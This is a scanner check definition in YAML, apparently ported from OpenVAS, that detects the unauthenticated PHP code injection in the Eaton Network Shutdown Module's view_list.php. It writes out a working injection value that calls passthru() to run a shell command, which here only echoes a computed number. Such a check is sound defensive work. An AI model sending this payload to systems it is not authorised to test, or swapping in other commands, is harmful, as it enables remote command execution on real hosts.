@@ -1,0 +1,137 @@
+# Eaton Network Shutdown Module — view_list.php PHP code injection (no CVE; BID 54161)
+#
+# view_list.php of the Eaton Network Shutdown Module 3.21 and earlier (the web interface of the UPS shutdown
+# agent, HTTPS port 4679 by default) builds a PHP expression from the paneStatusListSortBy parameter without
+# sanitising it, so a request that closes the expression and calls passthru() runs a shell command with the
+# privileges of the module.
+#
+# Detection (QoD 97):
+#   1. GET / must set an NSMID session cookie (the module's own web server).
+#   2. GET /view_list.php?paneStatusListSortBy=0"]) & passthru("echo NOCTIS$((A-B))");#  (percent-encoded), with
+#      A and B random six-digit numbers. Only a server that ran the command prints NOCTIS followed by the
+#      difference A-B, a value that is never sent, so a page that reflects the query cannot match. If the shell
+#      does not support $((..)), the same proof is retried with `expr A - B`.
+# The command only prints a computed number; nothing is written on the target. Because it executes a command
+# the feed is tagged intrusive (category rce).
+#
+# Ported from OpenVAS/Greenbone NVT 2012/gb_eaton_network_shutdown_module_54161.nasl. Differences: the NASL
+# runs commands whose output is matched against fixed patterns (id / ls); this feed prints a computed value
+# instead, the module's default port 4679 is also targeted (it must be identified as http or https), and the NSMID
+# cookie is checked on the home page with a normal request.
+uid: ff854770-fcdc-4142-9073-c2fdf33b7d85
+name: "Eaton Network Shutdown Module view_list.php PHP code execution"
+description: |
+  view_list.php of the Eaton Network Shutdown Module builds a PHP expression from the paneStatusListSortBy
+  request parameter without sanitising it, which lets an unauthenticated attacker run operating system
+  commands with the privileges of the module.
+
+  The check first requests the home page and continues only when the server sets the module's NSMID session
+  cookie. It then requests view_list.php with a parameter value that closes the expression and prints
+  NOCTIS followed by the difference of two random numbers, computed by the shell (and, if that gives no
+  proof, by expr). The finding fires only when that difference comes back, which proves the command ran;
+  a page that echoes the query cannot produce it. The command only prints a number and writes nothing.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [eaton, network-shutdown-module, ups, php, rce, code-injection, pre-auth, intrusive]
+services: [http, https]
+ports: [4679]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.securityfocus.com/bid/54161"
+  - "https://www.rapid7.com/db/modules/exploit/multi/http/eaton_nsm_code_exec/"
+  # OpenVAS/Greenbone NASL 2012/gb_eaton_network_shutdown_module_54161.nasl
+
+steps:
+  - id: build
+    action: script
+    code: |
+      let a = rand_int(800000, 999999);
+      let b = rand_int(100000, 299999);
+      let d = a - b;
+      let pre = "/view_list.php?paneStatusListSortBy=0%22%5D)%20%26%20passthru(%22";
+      let post = "%22)%3B%23";
+      #{ want: "NOCTIS" + d,
+         p1: pre + "echo%20NOCTIS%24((" + a + "-" + b + "))" + post,
+         p2: pre + "echo%20NOCTIS%60expr%20" + a + "%20-%20" + b + "%60" + post }
+    store_as: q
+
+  - id: init-home
+    action: set_var
+    var_name: home
+    var_value: {status: 0, headers: {}, body: ""}
+
+  - id: init-r1
+    action: set_var
+    var_name: r1
+    var_value: {status: 0, body: ""}
+
+  - id: init-r2
+    action: set_var
+    var_name: r2
+    var_value: {status: 0, body: ""}
+
+  - id: home
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "/"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: home
+
+  - id: gate
+    action: script
+    code: |
+      let c = "";
+      if type_of(home.headers) == "map" && home.headers.contains("set-cookie") { c = tolower(home.headers["set-cookie"]); }
+      #{ ok: stridx(c, "nsmid=") >= 0 }
+    store_as: gate
+
+  - id: run1
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{q.p1}}"
+    condition: "gate.ok"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 20
+    store_as: r1
+
+  - id: run2
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{q.p2}}"
+    condition: 'gate.ok && !(r1.status == 200 && type_of(r1.body) == "string" && stridx(r1.body, q.want) >= 0)'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 20
+    store_as: r2
+
+  - id: check
+    action: script
+    code: |
+      let b1 = if type_of(r1.body) == "string" { r1.body } else { "" };
+      let b2 = if type_of(r2.body) == "string" { r2.body } else { "" };
+      #{ ok: (r1.status == 200 && stridx(b1, q.want) >= 0) || (r2.status == 200 && stridx(b2, q.want) >= 0) }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Eaton Network Shutdown Module view_list.php PHP code execution"
+        description: "view_list.php of the Eaton Network Shutdown Module ran a shell command injected through the paneStatusListSortBy parameter: the page printed the difference of two random numbers that was computed on the server and never sent, which proves unauthenticated command execution."
+        remediation: "Upgrade the Eaton Network Shutdown Module to a release that fixes the view_list.php injection, and keep its web interface (default port 4679) off untrusted networks."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "GET view_list.php with an injected passthru(echo NOCTIS<A-B>) returned the server-computed value {{q.want}}"
+      stop: true
